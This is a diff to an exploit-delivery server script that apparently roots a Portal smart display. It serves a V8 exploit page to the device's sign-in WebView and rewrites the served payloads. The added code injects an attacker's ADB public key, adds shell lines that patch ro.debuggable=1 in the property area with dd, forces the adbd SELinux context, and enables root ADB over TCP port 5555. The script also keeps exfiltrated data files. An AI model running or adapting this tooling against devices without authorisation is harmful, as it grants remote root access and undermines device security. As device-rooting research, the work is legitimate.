@@ -32,6 +32,12 @@ so the sign-in WebView gets the exploit page itself.
 
 Differences from qLiteOut's copy of this file:
   * --signin page|refuse: what the sign-in start gets (see above).
+  * --www <dir>: serve exploit assets from a staged directory instead of
+    serve_www/ or 7_3_0_WIP/.
+  * --adb-root: inject the guarded ro.debuggable=1 build_prop patch before
+    the adbd re-arm in served root_adb.js (default off).
+  * --adbkey <file>: inject this ADB public key into served
+    root_adb_payload.js (replaces the embedded or placeholder key).
   * --launcher-apk: serves the launcher on /launcher.apk (the ESP32 build
     keeps it in a flash partition; rc.sh on the Portal downloads it over
     HTTP from the gateway).
@@ -39,6 +45,8 @@ Differences from qLiteOut's copy of this file:
     tested without admin rights on unprivileged ports.
   * runtime files (access.log, exfil_*.bin, ...) go to run/ instead of the
     script directory.
+  * hardcoded exploit gateway URLs (192.168.137.1 / 192.168.4.1) in served
+    root_adb.js are rewritten to --gw, matching this server's gateway.
   * Sockets are bound before the service loops start, so a port that is
     already in use stops the server with a clear message instead of leaving
     DNS silently dead. TCP SO_REUSEADDR is set before binding (the original
@@ -47,9 +55,11 @@ Differences from qLiteOut's copy of this file:
 Usage (sudo for the ports below 1024; --root defaults to the repository root):
   sudo python3 -I pspp_server.py --gw <this computer's address on the Portal's
         network> --all [--launcher-apk <path to vulcan-launcher.apk>]
+  sudo python3 -I pspp_server.py --gw <IP> --all --www build/www_fw73 \
+        --adb-root --adbkey ~/.android/adbkey.pub
 """
 
-import argparse, http.server, os, shutil, socket, socketserver, ssl, struct, sys, threading, time
+import argparse, http.server, os, re, shutil, socket, socketserver, ssl, struct, sys, threading, time
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 RUN_DIR = os.path.join(HERE, "run")   # access.log, exfil_*.bin, cmd_output.txt
@@ -76,6 +86,55 @@ SSO_REFUSED = (b'{"error":"invalid_grant","error_description":"Invalid refresh '
 
 def log(msg):
     print(f"[{time.strftime('%H:%M:%S')}] {msg}", flush=True)
+
+_ADB_KEY_RE = re.compile(r'(adbPubKey:\s*")[^"]*(")')
+_DEBUGGABLE_PATCH_JS = (
+    '          "F=/dev/__properties__/u:object_r:build_prop:s0",\n'
+    '          "O=$(grep -a -b -o ro.debuggable $F | head -1 | cut -d: -f1)",\n'
+    "          \"case $O in ''|*[!0-9]*) O=0;; esac\",\n"
+    '          "if [ $O -gt 100 ] && [ \\"$(dd if=$F bs=1 skip=$((O-92)) count=1 2>/dev/null)\\" = 0 ]; then printf 1 | dd of=$F bs=1 seek=$((O-92)) conv=notrunc 2>/dev/null; fi",\n'
+)
+_REARM_COMMENT = '          "# Re-arm adbd AFTER the ro.debuggable=1 patch (if any)",\n'
+_REARM_WITHOUT_ROOT = '          "echo -n u:r:adbd:s0>/proc/self/attr/current;setprop service.adb.tcp.port 5555",\n'
+_REARM_WITH_ROOT = '          "echo -n u:r:adbd:s0>/proc/self/attr/current;setprop service.adb.tcp.port 5555;setprop service.adb.root 1",\n'
+
+def read_adbkey(path):
+    with open(os.path.expanduser(path), "r", encoding="utf-8") as f:
+        parts = f.read().strip().split()
+    if not parts:
+        raise ValueError(f"ADB public key file is empty: {path}")
+    return f"{parts[0]} adb@host"
+
+def transform_root_adb_payload(data, adbkey=None):
+    if not adbkey:
+        return data
+    text = data.decode("utf-8")
+    text, n = _ADB_KEY_RE.subn(
+        lambda m: m.group(1) + adbkey + m.group(2), text, count=1)
+    if n != 1:
+        raise ValueError("adbPubKey field not found in root_adb_payload.js")
+    return text.encode("utf-8")
+
+def transform_root_adb(data, gw_ip, adb_root=False):
+    text = data.decode("utf-8").replace("\r\n", "\n")
+    # Point hardcoded diagnostic/launcher URLs at this server's gateway.
+    text = text.replace("192.168.137.1", gw_ip).replace("192.168.4.1", gw_ip)
+    if adb_root:
+        already_patched = ("grep -a -b -o ro.debuggable" in text or
+                           "grep -abom1 ro.debuggable" in text)
+        if not already_patched:
+            if _REARM_COMMENT in text:
+                text = text.replace(_REARM_COMMENT,
+                                    _DEBUGGABLE_PATCH_JS + _REARM_COMMENT, 1)
+            elif _REARM_WITHOUT_ROOT in text:
+                text = text.replace(_REARM_WITHOUT_ROOT,
+                                    _DEBUGGABLE_PATCH_JS + _REARM_WITH_ROOT, 1)
+            elif _REARM_WITH_ROOT in text:
+                text = text.replace(_REARM_WITH_ROOT,
+                                    _DEBUGGABLE_PATCH_JS + _REARM_WITH_ROOT, 1)
+            else:
+                raise ValueError("cannot inject --adb-root: unsupported root_adb.js re-arm layout")
+    return text.encode("utf-8")
 
 class ReuseTCPServer(socketserver.ThreadingTCPServer):
     # Class attributes, so they apply when the constructor binds the socket.
@@ -225,7 +284,8 @@ def run_ntp(s):
         log(f"NTP  reply -> {peer[0]}")
 
 # ------------------------------------------------------------- HTTP/HTTPS --
-def make_handler(www_dir, jwt_bytes, gw_ip, pup_file=None, launcher_apk=None, signin="page"):
+def make_handler(www_dir, jwt_bytes, gw_ip, pup_file=None, launcher_apk=None, signin="page",
+                 overrides=None):
     page_files = {
         "/":                      ("index.html", "text/html; charset=utf-8"),
         "/v8prim.js":             ("v8prim.js", "application/javascript; charset=utf-8"),
@@ -272,10 +332,12 @@ def make_handler(www_dir, jwt_bytes, gw_ip, pup_file=None, launcher_apk=None, si
 
         def _serve_page(self, path, fn):
             fpath = os.path.join(www_dir, fn[0])
-            if not os.path.exists(fpath):
-                self._send(404)
-                return
-            data = open(fpath, "rb").read()
+            data = overrides.get(fn[0]) if overrides else None
+            if data is None:
+                if not os.path.exists(fpath):
+                    self._send(404)
+                    return
+                data = open(fpath, "rb").read()
             if fn[0] == "index.html":
                 data = data.replace(b"{{CLIENT}}",
                                     self.client_address[0].encode())
@@ -452,15 +514,27 @@ def main():
     ap.add_argument("--signin", choices=("page", "refuse"), default="page",
                     help="what the Portal's sign-in WebView gets: the exploit "
                          "page (default) or the project's original error JSON")
+    ap.add_argument("--www", default=None,
+                    help="directory with exploit web assets (default: "
+                         "serve_www/ under --root, else 7_3_0_WIP/)")
+    ap.add_argument("--adb-root", action="store_true",
+                    help="inject the guarded ro.debuggable=1 patch before the "
+                         "adbd re-arm in served root_adb.js (default off)")
+    ap.add_argument("--adbkey", default=None,
+                    help="ADB public key file injected into served "
+                         "root_adb_payload.js (replaces embedded/placeholder key)")
     args = ap.parse_args()
 
     os.makedirs(RUN_DIR, exist_ok=True)
 
-    www_dir = os.path.join(args.root, "serve_www")
-    if not os.path.isdir(www_dir):
-        # The original repo keeps the assets directly in 7_3_0_WIP/.
-        if os.path.isfile(os.path.join(HERE, "index.html")):
-            www_dir = HERE
+    if args.www:
+        www_dir = os.path.abspath(os.path.expanduser(args.www))
+    else:
+        www_dir = os.path.join(args.root, "serve_www")
+        if not os.path.isdir(www_dir):
+            # The original repo keeps the assets directly in 7_3_0_WIP/.
+            if os.path.isfile(os.path.join(HERE, "index.html")):
+                www_dir = HERE
 
     def _find(rel):
         p = os.path.join(args.root, rel)
@@ -480,6 +554,24 @@ def main():
         sys.exit(f"exploit page files missing in {www_dir}")
     if args.launcher_apk and not os.path.isfile(args.launcher_apk):
         log(f"WARNING: launcher APK not found: {args.launcher_apk} (/launcher.apk will 404)")
+
+    overrides = {}
+    try:
+        adbkey_str = read_adbkey(args.adbkey) if args.adbkey else None
+        with open(os.path.join(www_dir, "root_adb_payload.js"), "rb") as f:
+            payload_data = f.read()
+        overrides["root_adb_payload.js"] = transform_root_adb_payload(payload_data, adbkey_str)
+        with open(os.path.join(www_dir, "root_adb.js"), "rb") as f:
+            root_adb_data = f.read()
+        overrides["root_adb.js"] = transform_root_adb(root_adb_data, args.gw, args.adb_root)
+    except (OSError, ValueError) as e:
+        sys.exit(f"asset preparation failed: {e}")
+    if args.adbkey:
+        log(f"adbkey: injected public key from {args.adbkey}")
+    elif b"__ADB_PUB_KEY__" in overrides["root_adb_payload.js"]:
+        log("WARNING: root_adb_payload.js contains __ADB_PUB_KEY__; pass --adbkey to inject your key")
+    if args.adb_root:
+        log("adb-root: ro.debuggable=1 patch injected into served root_adb.js")
 
     jwt_bytes = open(jwt_path, "rb").read()
     log(f"www={www_dir}  jwt={len(jwt_bytes)}B  cert={cert_path}")
@@ -517,7 +609,8 @@ def main():
     if args.pup:
         log(f"PUP={args.pup} ({os.path.getsize(args.pup)} bytes)")
     handler = make_handler(www_dir, jwt_bytes, args.gw, pup_file=args.pup,
-                           launcher_apk=args.launcher_apk, signin=args.signin)
+                           launcher_apk=args.launcher_apk, signin=args.signin,
+                           overrides=overrides)
     log(f"sign-in page: {'exploit page (unlock the Portal to see it)' if args.signin == 'page' else 'refused, as in the original project'}")
 
     try:
